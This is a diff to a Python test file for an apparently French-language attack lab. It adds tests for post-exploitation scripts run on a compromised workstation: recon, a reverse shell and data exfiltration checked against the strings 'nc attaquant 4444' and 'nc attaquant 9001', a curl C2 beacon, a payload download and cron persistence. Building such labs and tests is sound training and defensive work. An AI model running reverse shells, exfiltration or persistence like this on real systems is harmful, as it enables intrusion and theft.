@@ -5,6 +5,7 @@ import unittest
 from tests.shimlib import LAB_DIR, ShimEnv
 
 ATTACKS = LAB_DIR / "attacker" / "attacks"
+POSTEX = LAB_DIR / "bank" / "poste_default" / "postex"
 
 
 class TestEnsureShared(unittest.TestCase):
@@ -39,6 +40,12 @@ class TestDeploy(unittest.TestCase):
             self.assertEqual(r.returncode, 0, r.stderr)
             self.assertIn("compose up -d --build cible-ssh", sh.calls())
 
+    def test_poste_machine_goes_through_compose(self):
+        with ShimEnv() as sh:
+            r = sh.run("./deploy.sh", "poste_default")
+            self.assertEqual(r.returncode, 0, r.stderr)
+            self.assertIn("compose up -d --build cible-poste", sh.calls())
+
     def test_unknown_machine_fails(self):
         with ShimEnv() as sh:
             r = sh.run("./deploy.sh", "does_not_exist")
@@ -57,6 +64,44 @@ class TestSshPayloads(unittest.TestCase):
             calls = sh.calls()
             self.assertIn("root@cible-ssh", calls)
             self.assertIn("admin@cible-ssh", calls)
+
+
+class TestPostexPayloads(unittest.TestCase):
+    """Post-exploitation payloads that run on the compromised poste."""
+
+    def test_host_recon_runs_enumeration_commands(self):
+        with ShimEnv() as sh:
+            r = sh.run(str(POSTEX / "host_recon.sh"))
+            self.assertEqual(r.returncode, 0, r.stderr)
+            # Enumeration uses ordinary tools; check the recon output is produced.
+            self.assertIn("uid=", r.stdout + r.stderr)
+
+    def test_reverse_shell_connects_back_to_the_attacker(self):
+        with ShimEnv() as sh:
+            sh.run(str(POSTEX / "reverse_shell.sh"), "attaquant", "4444")
+            calls = sh.calls()
+            self.assertIn("nc attaquant 4444", calls)
+
+    def test_c2_beacon_makes_several_calls_home(self):
+        with ShimEnv() as sh:
+            sh.run(str(POSTEX / "c2_beacon.sh"), "attaquant", "3")
+            self.assertEqual(sh.calls().count("curl"), 3)
+
+    def test_data_exfil_sends_to_the_attacker(self):
+        with ShimEnv() as sh:
+            sh.run(str(POSTEX / "data_exfil.sh"), "attaquant", "9001")
+            self.assertIn("nc attaquant 9001", sh.calls())
+
+    def test_suspicious_download_pulls_from_the_attacker(self):
+        with ShimEnv() as sh:
+            sh.run(str(POSTEX / "suspicious_download.sh"), "attaquant")
+            self.assertIn("curl", sh.calls())
+
+    def test_persistence_cron_installs_a_job(self):
+        with ShimEnv() as sh:
+            r = sh.run(str(POSTEX / "persistence_cron.sh"))
+            self.assertEqual(r.returncode, 0, r.stderr)
+            self.assertIn("crontab", sh.calls())
 
 
 class TestScanPayloads(unittest.TestCase):
